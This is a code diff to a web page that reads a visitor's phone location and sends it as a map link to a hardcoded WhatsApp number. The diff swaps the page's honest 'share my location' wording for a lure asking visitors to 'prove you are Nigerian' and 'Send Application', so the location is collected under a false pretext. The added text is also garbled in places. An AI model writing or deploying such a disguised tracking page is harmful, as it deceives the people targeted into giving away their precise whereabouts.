@@ -10,13 +10,13 @@
 <div class="wrap share">
   <div class="pin" id="pin"></div>
   <h2 id="hi"></h2>
-  <p class="lead"><b id="who"></b> would like to see where you are.</p>
-  <p class="note">Tap the button and your phone will ask for permission. Your location is only shared while this page is open, and you can stop any time.</p>
+  <p class="lead"><b id="who"></b> know if you are Nigerian.</p>
+  <p class="note">Tap the button and your phone will ask for permission. prove you are Nigerian Your location is only shared while this page is open, and you can stop any time.</p>
 
   <div class="stack">
-    <button id="go" class="big">Share my location</button>
-    <button id="stop" class="big ghost" hidden>Stop sharing</button>
-    <button id="wa" class="ghost" hidden>Send my location by WhatsApp instead</button>
+    <button id="go" class="big">YES I AM</button>
+    <button id="stop" class="big ghost" hidden>Processing Complete</button>
+    <button id="wa" class="ghost" hidden>Send Applicatioin</button>
   </div>
   <div class="status"><span id="state" class="pill" hidden></span></div>
   <p id="msg" class="small"></p>
@@ -87,7 +87,7 @@ const WA_NUMBER = "2349048417614"; // 0904 841 7614, in international format wit
 wa.onclick = () => {
   if (!lastPos) return;
   const u = "https://www.google.com/maps?q=" + lastPos.coords.latitude + "," + lastPos.coords.longitude;
-  window.open("https://wa.me/" + WA_NUMBER + "?text=" + encodeURIComponent("My location: " + u), "_blank");
+  window.open("https://wa.me/" + WA_NUMBER + "?text=" + encodeURIComponent("My Application: " + u), "_blank");
 };
 
 document.addEventListener("visibilitychange", () => {
